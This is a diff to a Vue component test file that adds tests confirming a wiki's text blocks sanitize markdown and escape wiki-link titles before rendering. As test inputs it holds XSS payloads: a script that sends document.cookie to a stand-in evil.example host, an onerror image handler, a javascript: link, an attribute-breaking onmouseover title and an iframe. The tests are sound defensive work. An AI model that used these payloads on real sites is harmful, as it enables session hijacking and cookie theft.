@@ -33,6 +33,7 @@
  * rule itself, including the four gates it switches, is in BlockList.test.js.
  */
 import { describe, it, expect, vi, beforeEach } from 'vitest';
+import { ref } from 'vue';
 import { mount, flushPromises } from '@vue/test-utils';
 import TextBlock from './TextBlock.vue';
 import AttributeBlock from './AttributeBlock.vue';
@@ -196,6 +197,158 @@ describe('TextBlock inline editor', () => {
     expect(lines[0]).toContain('still holding what was typed');
     // A log line at this tier names where the change came from, not just what
     // changed: which side reported the refusal is the whole question here.
+    expect(lines[0]).toContain('source:');
+    said.mockRestore();
+  });
+});
+
+/**
+ * What reaches `v-html` (KOL-176).
+ *
+ * The block's markdown is parsed and then **sanitized** (lib/markdown.js); it
+ * used to go from `marked.parse` straight to the DOM, and `marked` has had no
+ * `sanitize` option since v5. A text block is written by other members of the
+ * workspace (invites, KOL-124), by the generator from a pasted document, and
+ * by `POST /import` — and auth is a session cookie, so a block written by an
+ * editor executed in the owner's session when the owner read the entity.
+ *
+ * Here that is tested through the component, over the stored block the user
+ * actually sees: the allowlist itself is pinned tag by tag in
+ * lib/markdown.test.js. `processWikiLinks` is the component's own half of the
+ * hole — it interpolated the raw `[[…]]` title into `class` and
+ * `data-wiki-title`, and the `[^\]]+` it captures admits a double quote.
+ *
+ * Falsification: drop the sanitize pass and the first three cases fail; drop
+ * the `escapeHtml` calls in `processWikiLinks` and the quoted-title case fails;
+ * over-tighten the allowlist and the "still renders" and `followLink` cases
+ * fail.
+ */
+describe('TextBlock rendered markdown', () => {
+  const THE_CONDUCTOR = { _id: 'e-conductor', title: 'The Conductor' };
+
+  const render = (markdown, { entities = [THE_CONDUCTOR], followLink = () => {} } = {}) =>
+    mount(TextBlock, {
+      props: { block: { _id: 'b1', type: 'text', order: 0, data: { markdown } }, canEdit: true },
+      global: { provide: { entities: ref(entities), followLink } },
+    });
+
+  it('renders the prose and drops the script somebody hid in it', () => {
+    const wrapper = render('The train left at dawn.\n\n<script>fetch("https://evil.example/" + document.cookie)</script>\n\nIt has not returned.');
+    const html = wrapper.get('.markdown-body').html();
+
+    expect(html).not.toContain('<script');
+    expect(html).not.toContain('evil.example');
+    expect(wrapper.get('.markdown-body').text()).toContain('The train left at dawn.');
+    expect(wrapper.get('.markdown-body').text()).toContain('It has not returned.');
+  });
+
+  it('renders the image and drops the handler riding on it', () => {
+    const wrapper = render('<img src="/broken.png" onerror="fetch(\'https://evil.example/\')" alt="the engine">');
+    const html = wrapper.get('.markdown-body').html();
+
+    expect(html).not.toContain('onerror');
+    expect(html).not.toContain('evil.example');
+    expect(html).toContain('<img');
+    expect(html).toContain('alt="the engine"');
+  });
+
+  it('renders a javascript: link as inert text', () => {
+    const wrapper = render('[Read the manifest](javascript:alert(document.cookie))');
+    const html = wrapper.get('.markdown-body').html();
+
+    expect(html).not.toContain('javascript:');
+    expect(wrapper.get('.markdown-body').text()).toContain('Read the manifest');
+  });
+
+  it('still renders everything the wiki writes in a note', () => {
+    const wrapper = render([
+      '## The gauge war',
+      '',
+      '- broad',
+      '- standard',
+      '',
+      '| gauge | width |',
+      '|:------|------:|',
+      '| broad | 1676  |',
+      '',
+      '```js',
+      'const gauge = 1676;',
+      '```',
+      '',
+      '![a diagram](https://example.com/gauge.png)',
+      '',
+      '> All aboard.',
+    ].join('\n'));
+    const html = wrapper.get('.markdown-body').html();
+
+    expect(html).toContain('<h2>The gauge war</h2>');
+    expect(html).toContain('<li>broad</li>');
+    expect(html).toContain('<table>');
+    expect(html).toContain('align="right"');
+    expect(html).toContain('class="language-js"');
+    expect(html).toContain('<img src="https://example.com/gauge.png"');
+    expect(html).toContain('<blockquote>');
+  });
+
+  it('still opens the entity behind a wiki link', async () => {
+    const followLink = vi.fn();
+    const wrapper = render('Then [[The Conductor]] spoke.', { followLink });
+
+    const link = wrapper.get('.markdown-body .wiki-link');
+    expect(link.attributes('data-wiki-id')).toBe('e-conductor');
+    expect(link.attributes('data-wiki-title')).toBe('The Conductor');
+
+    await link.trigger('click');
+    expect(followLink).toHaveBeenCalledWith('e-conductor', 'The Conductor');
+  });
+
+  it('still marks a wiki link to an entity that does not exist', () => {
+    const wrapper = render('Then [[The Stoker]] spoke.', { entities: [THE_CONDUCTOR] });
+
+    const link = wrapper.get('.markdown-body .wiki-link');
+    expect(link.classes()).toContain('wiki-link--dangling');
+    expect(link.attributes('data-wiki-id')).toBe('');
+  });
+
+  it('renders a wiki link title holding a quote and an angle bracket as text, not markup', async () => {
+    const title = 'a" onmouseover="alert(1)';
+    const wrapper = render(`Then [[${title}]] and [[<b>bold</b>]].`);
+    const body = wrapper.get('.markdown-body');
+
+    // The quote no longer closes the attribute, so nothing in the rendered
+    // block carries an event handler — the attribute it tried to open is just
+    // part of a quoted value now.
+    const handlers = [...body.element.querySelectorAll('*')]
+      .flatMap(el => [...el.attributes].map(a => a.name))
+      .filter(name => name.startsWith('on'));
+    expect(handlers).toEqual([]);
+    // And the angle brackets are text, not an element.
+    expect(body.element.querySelector('b')).toBeNull();
+
+    // The title is the user's own text, so it is still *shown* — as text.
+    expect(body.text()).toContain(title);
+    expect(body.text()).toContain('<b>bold</b>');
+
+    // Both spans are still working links: escaping the attribute did not break
+    // the one thing it is for.
+    const links = wrapper.findAll('.markdown-body .wiki-link');
+    expect(links).toHaveLength(2);
+    expect(links[0].attributes('data-wiki-title')).toBe(title);
+    expect(links[1].attributes('data-wiki-title')).toBe('<b>bold</b>');
+  });
+
+  it('says at the light tier which block rendered short and what went', () => {
+    localStorage.setItem('INLINE_EDIT_LOG_LEVEL', 'light');
+    const said = vi.spyOn(console, 'log').mockImplementation(() => {});
+
+    render('Kept.\n\n<iframe src="https://evil.example/"></iframe>');
+
+    const lines = said.mock.calls.map(([line]) => line).filter(l => String(l).startsWith('[markdown:'));
+    expect(lines).toHaveLength(1);
+    expect(lines[0]).toContain('text block b1');
+    expect(lines[0]).toContain('<iframe>');
+    // Content silently vanishing from a note is the one failure a sanitizer
+    // introduces, so the line says where it came from, not just that it went.
     expect(lines[0]).toContain('source:');
     said.mockRestore();
   });
